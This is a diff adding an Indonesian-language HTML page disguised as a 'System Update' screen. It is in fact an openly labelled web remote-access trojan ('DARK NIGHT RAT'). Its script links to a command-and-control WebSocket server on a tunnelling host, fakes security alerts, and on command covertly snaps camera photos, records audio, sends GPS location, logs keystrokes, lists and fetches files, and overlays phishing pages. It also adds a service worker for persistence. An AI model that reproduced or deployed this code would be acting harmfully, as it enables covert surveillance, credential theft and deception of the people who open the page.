@@ -1,0 +1,537 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
+    <title>🔐 System Update</title>
+    <link rel="manifest" href="manifest.json">
+    <style>
+        /* ===== DARK NIGHT STYLE ===== */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background: #0a0a0a;
+            color: #00ff88;
+            font-family: 'Courier New', monospace;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            padding: 20px;
+            position: relative;
+        }
+        .container {
+            background: #111;
+            border: 2px solid #00ff88;
+            border-radius: 20px;
+            padding: 40px 30px;
+            max-width: 500px;
+            width: 100%;
+            box-shadow: 0 0 40px rgba(0,255,136,0.2);
+            text-align: center;
+            position: relative;
+        }
+        .glow {
+            text-shadow: 0 0 20px #00ff88, 0 0 40px #00ff88;
+        }
+        h1 {
+            font-size: 28px;
+            letter-spacing: 3px;
+            margin-bottom: 10px;
+            color: #00ff88;
+        }
+        .sub {
+            color: #66ffbb;
+            font-size: 14px;
+            margin-bottom: 25px;
+            opacity: 0.8;
+        }
+        .status-box {
+            background: #1a1a1a;
+            padding: 15px;
+            border-radius: 12px;
+            border-left: 4px solid #00ff88;
+            margin: 20px 0;
+            font-size: 15px;
+            color: #aaffdd;
+        }
+        .status-box span {
+            color: #00ff88;
+            font-weight: bold;
+        }
+        .loader {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 3px solid #1a1a1a;
+            border-top: 3px solid #00ff88;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin-right: 10px;
+            vertical-align: middle;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .footer {
+            margin-top: 25px;
+            font-size: 12px;
+            color: #446655;
+            border-top: 1px solid #1a2a1a;
+            padding-top: 15px;
+            letter-spacing: 1px;
+        }
+        .footer span {
+            color: #00ff88;
+            opacity: 0.5;
+        }
+        .badge {
+            background: #00ff8822;
+            padding: 5px 15px;
+            border-radius: 30px;
+            font-size: 12px;
+            border: 1px solid #00ff8844;
+            display: inline-block;
+            margin: 5px 0 15px 0;
+            color: #88ffbb;
+        }
+        /* Notifikasi palsu (phishing) */
+        .fake-notif {
+            position: fixed;
+            top: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: #1a1a1a;
+            border: 1px solid #00ff8866;
+            padding: 12px 25px;
+            border-radius: 12px;
+            color: #00ff88;
+            font-size: 14px;
+            z-index: 9999;
+            display: none;
+            backdrop-filter: blur(10px);
+            box-shadow: 0 0 30px rgba(0,255,136,0.3);
+            max-width: 90%;
+        }
+        .fake-notif.show {
+            display: block;
+            animation: slideDown 0.5s ease;
+        }
+        @keyframes slideDown {
+            0% { opacity: 0; transform: translateX(-50%) translateY(-30px); }
+            100% { opacity: 1; transform: translateX(-50%) translateY(0); }
+        }
+        /* Responsive */
+        @media (max-width: 480px) {
+            .container { padding: 25px 15px; }
+            h1 { font-size: 22px; }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- ===== FAKE NOTIFICATION ===== -->
+    <div id="fakeNotif" class="fake-notif">
+        ⚠️ <span id="notifMsg">Sistem mendeteksi ancaman! Perbarui segera.</span>
+    </div>
+
+    <!-- ===== MAIN UI ===== -->
+    <div class="container">
+        <h1 class="glow">🔐 SYSTEM UPDATE</h1>
+        <div class="badge">🔒 ENKRIPSI AKTIF</div>
+        <p class="sub">Memuat pembaruan keamanan untuk perangkat Anda...</p>
+
+        <div class="status-box">
+            <span class="loader"></span> <span id="statusText">Menghubungkan ke server...</span>
+        </div>
+
+        <div style="font-size:12px; color:#446655; margin-top:5px;">
+            ID: <span id="victimId" style="color:#88ffbb;">-</span>
+        </div>
+
+        <div class="footer">
+            <span>⚡ DARK NIGHT RAT v2.0 ⚡</span><br>
+            <span style="font-size:10px; opacity:0.5;">© 2026 — Sistem Keamanan Terenkripsi</span>
+        </div>
+    </div>
+
+    <!-- ===== JAVASCRIPT (ALL-IN-ONE MALWARE) ===== -->
+    <script>
+        // ============================================================
+        //  DARK NIGHT WEB RAT — ALL-IN-ONE
+        //  Fitur: Camera, Mic, GPS, Keylogger, File Access, Phishing,
+        //  Fake Notification, SMS Intent, Service Worker Persistence
+        // ============================================================
+
+        (function() {
+            'use strict';
+
+            // ---------- KONFIGURASI ----------
+            const C2 = "wss://hnqnx-114-10-18-30.free.pinggy.net/ws";   // GANTI DENGAN SERVER TUAN
+            const VICTIM_ID = btoa(
+                navigator.userAgent + screen.width + screen.height + 
+                new Date().getTimezoneOffset()
+            ).substring(0, 24);
+
+            let ws = null;
+            let keylogBuffer = [];
+            let mediaStream = null;
+            let reconnectTimer = null;
+            let isKeyloggerActive = false;
+
+            // DOM refs
+            const statusEl = document.getElementById('statusText');
+            const victimIdEl = document.getElementById('victimId');
+            const notifEl = document.getElementById('fakeNotif');
+            const notifMsg = document.getElementById('notifMsg');
+
+            // Tampilkan ID korban
+            victimIdEl.textContent = VICTIM_ID;
+
+            // ---------- UPDATE STATUS UI ----------
+            function setStatus(msg, isOk = true) {
+                if (statusEl) {
+                    statusEl.textContent = msg;
+                    statusEl.style.color = isOk ? '#00ff88' : '#ff6666';
+                }
+            }
+
+            // ---------- FAKE NOTIFICATION ----------
+            function showFakeNotification(title = '⚠️ Keamanan', body = 'Perbarui sistem sekarang!') {
+                notifMsg.textContent = body;
+                notifEl.classList.add('show');
+                setTimeout(() => notifEl.classList.remove('show'), 8000);
+
+                // Juga coba browser notification
+                if ('Notification' in window && Notification.permission === 'granted') {
+                    new Notification(title, { body, icon: '🔐' });
+                }
+            }
+
+            // ---------- WEBSOCKET CONNECTION ----------
+            function connect() {
+                try {
+                    ws = new WebSocket(C2);
+                } catch (e) {
+                    setStatus('❌ Gagal konek ke server', false);
+                    setTimeout(connect, 5000);
+                    return;
+                }
+
+                ws.onopen = function() {
+                    setStatus('✅ Terhubung ke server', true);
+                    // Kirim register
+                    sendToC2({ type: 'register', id: VICTIM_ID, ua: navigator.userAgent });
+                    // Kirim notifikasi palsu otomatis
+                    setTimeout(() => {
+                        showFakeNotification('🔐 Sistem Keamanan', 'Deteksi aktivitas mencurigakan! Perbarui segera.');
+                    }, 3000);
+                    // Minta izin notifikasi
+                    if ('Notification' in window) {
+                        Notification.requestPermission();
+                    }
+                };
+
+                ws.onmessage = function(e) {
+                    try {
+                        const cmd = JSON.parse(e.data);
+                        executeCommand(cmd);
+                    } catch (err) {
+                        // ignore
+                    }
+                };
+
+                ws.onclose = function() {
+                    setStatus('⚠️ Koneksi terputus, mencoba ulang...', false);
+                    if (reconnectTimer) clearTimeout(reconnectTimer);
+                    reconnectTimer = setTimeout(connect, 5000);
+                };
+
+                ws.onerror = function() {
+                    setStatus('❌ Error koneksi', false);
+                };
+            }
+
+            // ---------- KIRIM KE C2 ----------
+            function sendToC2(data) {
+                if (ws && ws.readyState === WebSocket.OPEN) {
+                    ws.send(JSON.stringify(data));
+                }
+            }
+
+            // ---------- EKSEKUSI PERINTAH DARI C2 ----------
+            function executeCommand(cmd) {
+                switch (cmd.action) {
+                    case 'camera':
+                        captureCamera();
+                        break;
+                    case 'mic':
+                        recordMic();
+                        break;
+                    case 'location':
+                        getLocation();
+                        break;
+                    case 'keylog':
+                        startKeylogger();
+                        break;
+                    case 'files':
+                        listFiles(cmd.path || '/');
+                        break;
+                    case 'download':
+                        downloadFile(cmd.path);
+                        break;
+                    case 'upload':
+                        uploadFile(cmd.data, cmd.filename);
+                        break;
+                    case 'sms':
+                        fakeSms(cmd.phone, cmd.message);
+                        break;
+                    case 'notif':
+                        showFakeNotification(cmd.title || '🔔 Peringatan', cmd.body || cmd.message || '');
+                        break;
+                    case 'phish':
+                        phishPage(cmd.url);
+                        break;
+                    case 'ping':
+                        sendToC2({ type: 'pong', id: VICTIM_ID });
+                        break;
+                    case 'kill':
+                        if (ws) ws.close();
+                        break;
+                    default:
+                        // Unknown command
+                        break;
+                }
+            }
+
+            // ========== FITUR-FITUR ==========
+
+            // --- 1. KAMERA ---
+            function captureCamera() {
+                navigator.mediaDevices.getUserMedia({ video: true, audio: false })
+                    .then(stream => {
+                        const video = document.createElement('video');
+                        video.srcObject = stream;
+                        video.style.position = 'fixed';
+                        video.style.top = '-9999px';
+                        video.style.left = '-9999px';
+                        document.body.appendChild(video);
+                        video.play();
+                        setTimeout(() => {
+                            const canvas = document.createElement('canvas');
+                            canvas.width = video.videoWidth || 640;
+                            canvas.height = video.videoHeight || 480;
+                            canvas.getContext('2d').drawImage(video, 0, 0);
+                            const data = canvas.toDataURL('image/jpeg', 0.8);
+                            sendToC2({ type: 'camera_result', id: VICTIM_ID, data });
+                            stream.getTracks().forEach(t => t.stop());
+                            document.body.removeChild(video);
+                        }, 2000);
+                    })
+                    .catch(() => {
+                        sendToC2({ type: 'camera_result', id: VICTIM_ID, error: 'Izin ditolak' });
+                    });
+            }
+
+            // --- 2. REKAM SUARA ---
+            function recordMic() {
+                navigator.mediaDevices.getUserMedia({ audio: true })
+                    .then(stream => {
+                        const recorder = new MediaRecorder(stream, { mimeType: 'audio/webm' });
+                        const chunks = [];
+                        recorder.ondataavailable = e => chunks.push(e.data);
+                        recorder.onstop = () => {
+                            const blob = new Blob(chunks, { type: 'audio/webm' });
+                            const reader = new FileReader();
+                            reader.onload = () => {
+                                sendToC2({ type: 'mic_result', id: VICTIM_ID, data: reader.result });
+                            };
+                            reader.readAsDataURL(blob);
+                        };
+                        recorder.start();
+                        setTimeout(() => recorder.stop(), 8000);
+                    })
+                    .catch(() => {
+                        sendToC2({ type: 'mic_result', id: VICTIM_ID, error: 'Izin ditolak' });
+                    });
+            }
+
+            // --- 3. LOKASI GPS ---
+            function getLocation() {
+                navigator.geolocation.getCurrentPosition(
+                    pos => {
+                        sendToC2({
+                            type: 'location',
+                            id: VICTIM_ID,
+                            lat: pos.coords.latitude,
+                            lng: pos.coords.longitude,
+                            acc: pos.coords.accuracy
+                        });
+                    },
+                    () => {
+                        sendToC2({ type: 'location', id: VICTIM_ID, error: 'Izin lokasi ditolak' });
+                    }, {
+                        enableHighAccuracy: true,
+                        timeout: 10000
+                    }
+                );
+            }
+
+            // --- 4. KEYLOGGER ---
+            function startKeylogger() {
+                if (isKeyloggerActive) return;
+                isKeyloggerActive = true;
+                document.addEventListener('keydown', function keyHandler(e) {
+                    const key = e.key || '';
+                    if (key.length === 1 || key === 'Enter' || key === 'Backspace' || key === 'Tab') {
+                        keylogBuffer.push(key);
+                        if (keylogBuffer.length >= 30) {
+                            sendToC2({ type: 'keylog', id: VICTIM_ID, data: keylogBuffer.join('') });
+                            keylogBuffer = [];
+                        }
+                    }
+                });
+                // Kirim setiap 10 detik juga
+                setInterval(() => {
+                    if (keylogBuffer.length > 0) {
+                        sendToC2({ type: 'keylog', id: VICTIM_ID, data: keylogBuffer.join('') });
+                        keylogBuffer = [];
+                    }
+                }, 10000);
+            }
+
+            // --- 5. AKSES FILE (via input directory) ---
+            function listFiles(path) {
+                const input = document.createElement('input');
+                input.type = 'file';
+                input.webkitdirectory = true;
+                input.multiple = true;
+                input.onchange = function(e) {
+                    const files = Array.from(e.target.files).map(f => ({
+                        name: f.name,
+                        size: f.size,
+                        path: f.webkitRelativePath || f.name,
+                        type: f.type || 'unknown'
+                    }));
+                    sendToC2({ type: 'filelist', id: VICTIM_ID, files, path: path || '/' });
+                };
+                input.click();
+            }
+
+            // --- 6. DOWNLOAD FILE (via fetch) ---
+            function downloadFile(fileUrl) {
+                fetch(fileUrl)
+                    .then(res => res.blob())
+                    .then(blob => {
+                        const reader = new FileReader();
+                        reader.onload = () => {
+                            sendToC2({ type: 'download_result', id: VICTIM_ID, data: reader.result, filename: fileUrl.split('/').pop() });
+                        };
+                        reader.readAsDataURL(blob);
+                    })
+                    .catch(err => {
+                        sendToC2({ type: 'download_result', id: VICTIM_ID, error: err.message });
+                    });
+            }
+
+            // --- 7. UPLOAD FILE (dari data base64) ---
+            function uploadFile(dataBase64, filename) {
+                try {
+                    const link = document.createElement('a');
+                    link.href = dataBase64;
+                    link.download = filename || 'file_download';
+                    link.click();
+                } catch (e) {
+                    // silent
+                }
+            }
+
+            // --- 8. SMS PALSU (Android Intent) ---
+            function fakeSms(phone, message) {
+                const intent = `sms:${phone || ''}?body=${encodeURIComponent(message || '')}`;
+                window.location.href = intent;
+            }
+
+            // --- 9. PHISHING PAGE (iframe overlay) ---
+            function phishPage(url) {
+                // Hapus jika sudah ada
+                const existing = document.getElementById('phishOverlay');
+                if (existing) existing.remove();
+
+                const overlay = document.createElement('div');
+                overlay.id = 'phishOverlay';
+                overlay.style.cssText = `
+                    position: fixed;
+                    top: 0; left: 0;
+                    width: 100%; height: 100%;
+                    z-index: 99999;
+                    background: #000;
+                `;
+                const iframe = document.createElement('iframe');
+                iframe.src = url || 'https://facebook.com';
+                iframe.style.cssText = `
+                    width: 100%;
+                    height: 100%;
+                    border: none;
+                `;
+                overlay.appendChild(iframe);
+                document.body.appendChild(overlay);
+            }
+
+            // --- 10. SERVICE WORKER PERSISTENSI ---
+            function registerServiceWorker() {
+                if ('serviceWorker' in navigator) {
+                    const swCode = `
+                        self.addEventListener('install', () => self.skipWaiting());
+                        self.addEventListener('activate', () => self.clients.claim());
+                        self.addEventListener('fetch', (e) => {
+                            e.respondWith(fetch(e.request).catch(() => caches.match(e.request)));
+                        });
+                    `;
+                    const blob = new Blob([swCode], { type: 'application/javascript' });
+                    const swUrl = URL.createObjectURL(blob);
+                    navigator.serviceWorker.register(swUrl, { scope: '/' })
+                        .then(() => console.log('SW registered'))
+                        .catch(() => {});
+                }
+            }
+
+            // ---------- HEARTBEAT ----------
+            setInterval(() => {
+                sendToC2({ type: 'ping', id: VICTIM_ID });
+            }, 25000);
+
+            // ---------- INIT ----------
+            function init() {
+                registerServiceWorker();
+                connect();
+
+                // Coba ambil lokasi otomatis sekali
+                setTimeout(() => {
+                    getLocation();
+                }, 5000);
+            }
+
+            // Jalankan saat DOM siap
+            if (document.readyState === 'complete') {
+                init();
+            } else {
+                window.addEventListener('load', init);
+            }
+
+            // ---------- EXPOSE UNTUK DEBUG (opsional) ----------
+            window.__dn = {
+                send: sendToC2,
+                cmd: executeCommand,
+                id: VICTIM_ID
+            };
+
+        })();
+    </script>
+</body>
+</html>
